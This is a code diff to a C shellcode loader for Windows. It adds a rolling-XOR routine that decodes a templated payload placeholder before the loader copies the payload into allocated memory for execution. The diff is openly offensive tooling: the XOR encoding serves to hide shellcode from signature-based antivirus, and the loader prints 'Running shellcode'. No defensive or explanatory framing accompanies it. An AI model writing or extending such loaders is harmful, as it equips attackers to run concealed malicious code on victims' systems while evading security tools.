@@ -2,6 +2,19 @@
 #include <windows.h>
 #include <stdio.h>
 
+void decode_rolling_xor(void * buf, size_t size, unsigned char initial_key) {
+    unsigned char current_key = initial_key;
+    
+    for (unsigned int i = 0; i < size; i++) {
+        unsigned char encrypted_byte = ((unsigned char *)buf)[i];
+        unsigned char positional_key = (current_key + i) % 256;
+
+        ((unsigned char *)buf)[i] = encrypted_byte ^ positional_key;
+        
+        current_key = encrypted_byte;
+    }
+}
+
 int run_payload() {
 
     if (AttachConsole(ATTACH_PARENT_PROCESS)) {
@@ -11,7 +24,8 @@ int run_payload() {
     }    
     printf("Running shellcode...\n");
     {payload}
-    SIZE_T bufsize = sizeof(buf);
+    decode_rolling_xor(payload, sizeof(payload), 0xAA); 
+    SIZE_T bufsize = sizeof(payload);
 
     // 1. Allocate a private memory block with Read/Write permissions
     LPVOID exec_mem = VirtualAlloc(
@@ -27,7 +41,7 @@ int run_payload() {
     }
 
     // 2. Copy the shellcode bytes into the allocated memory
-    RtlCopyMemory(exec_mem, buf, bufsize);
+    RtlCopyMemory(exec_mem, payload, bufsize);
 
     // 3. Change memory permissions to Execute (safer than creating RWX directly)
     DWORD old_protect;
